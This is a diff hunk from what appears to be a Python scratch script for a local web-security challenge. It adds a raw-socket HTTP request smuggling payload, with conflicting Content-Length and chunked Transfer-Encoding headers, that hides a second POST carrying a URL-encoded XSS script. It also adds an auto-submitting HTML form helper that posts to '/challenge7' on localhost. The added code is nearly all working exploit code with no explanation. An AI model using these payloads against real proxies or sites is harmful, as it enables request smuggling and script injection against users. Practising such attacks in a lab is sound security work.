@@ -21,6 +21,47 @@
 
 from socket import socket
 
+s = socket()
+s.connect(("127.0.0.1", 8000))
+s.sendall(b'''POST /proxy?path=/demo1/login HTTP/1.1\r
+Host: good.bad\r
+Content-Length: 4\r
+Transfer-Encoding: chunked\r
+\r
+8a\r
+POST /challenge7 HTTP/1.1\r\nHost: good.bad\r\nContent-Length: 56\r\nConnection: keep-alive\r\n\r\nname=alice%3Cscript%3Ealert%281%29%3C%2Fscript%3E\r
+0\r
+\r
+''')
+r = s.recv(4096)
+s.close()
+r
+
+import os
+import tempfile
+import webbrowser
+
+def open_post_in_browser(url, data):
+    inputs = "\n".join(f'<input type="hidden" name="{k}" value="{v}">' for k, v in data.items())
+    html = f"""
+    <!DOCTYPE html>
+    <html>
+    <body onload="document.forms[0].submit()">
+        <form action="{url}" method="POST">
+            {inputs}
+        </form>
+        <p>Redirection en cours...</p>
+    </body>
+    </html>
+    """
+    with tempfile.NamedTemporaryFile("w", delete=False, suffix=".html", encoding="utf-8") as f:
+        f.write(html)
+        temp_path = f.name
+    webbrowser.open(f"file://{os.path.abspath(temp_path)}")
+
+open_post_in_browser("http://localhost:8000/proxy?path=/challenge7", {"name": "alice"})
+exit()
+
 # working good
 s = socket()
 s.connect(("127.0.0.1", 8000))
